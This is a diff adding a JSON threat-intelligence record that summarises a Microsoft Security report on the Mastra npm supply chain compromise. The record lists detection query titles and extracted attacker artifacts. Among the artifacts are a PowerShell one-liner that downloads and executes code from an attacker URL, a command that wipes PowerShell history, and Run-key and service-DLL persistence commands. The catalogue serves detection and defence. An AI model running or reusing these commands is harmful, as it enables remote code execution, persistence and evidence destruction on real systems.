@@ -1,0 +1,68 @@
+{
+ "id": "2026-06-18-microsoft-from-package-to-postinstall-payload-inside-the-mastra-npm",
+ "source": "microsoft",
+ "sourceName": "Microsoft Security",
+ "title": "From package to postinstall payload: Inside the Mastra npm supply chain compromise by Sapphire Sleet",
+ "url": "https://www.microsoft.com/en-us/security/blog/2026/06/17/postinstall-payload-inside-mastra-npm-supply-chain-compromise/",
+ "published": "2026-06-18",
+ "summary": "A poisoned npm package infected 140+ projects with a hidden payload. This report highlights how to detect, hunt, and defend against supply chain attacks using Microsoft Defender and actionable threat intelligence.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "KQL",
+   "title": "Detect postinstall execution of setup.cjs",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "Outbound connections to C2 infrastructure",
+   "tables": [
+    "DeviceNetworkEvents"
+   ]
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "node setup.cjs --no-warnings (v1.11.22)",
+   "program": "node.exe",
+   "section": "Typosquat analysis: easy-day-js"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -w h -c \"iwr -UseBasicParsing https://teams.onweblive.org/api/update/8555575039/4|iex\"",
+   "program": "powershell.exe",
+   "section": "TLS bypass to self-deletion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Remove-Item (Get-PSReadLineOption).HistorySavePath -Force Set-PSReadLineOption -HistorySaveStyle SaveNothing",
+   "section": "TLS bypass to self-deletion"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\system.bat",
+   "section": "TLS bypass to self-deletion"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "TLS bypass to self-deletion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc create scdev binPath= \"c:\\windows\\system32\\svchost.exe -k scdev\" type= share start= auto reg add HKLM\\SYSTEM\\CurrentControlSet\\services\\scdev\\Parameters /v ServiceDll /t REG_EXPAND_SZ /d c:\\windows\\system32\\scdev.dll /f",
+   "program": "sc.exe",
+   "section": "TLS bypass to self-deletion"
+  }
+ ]
+}
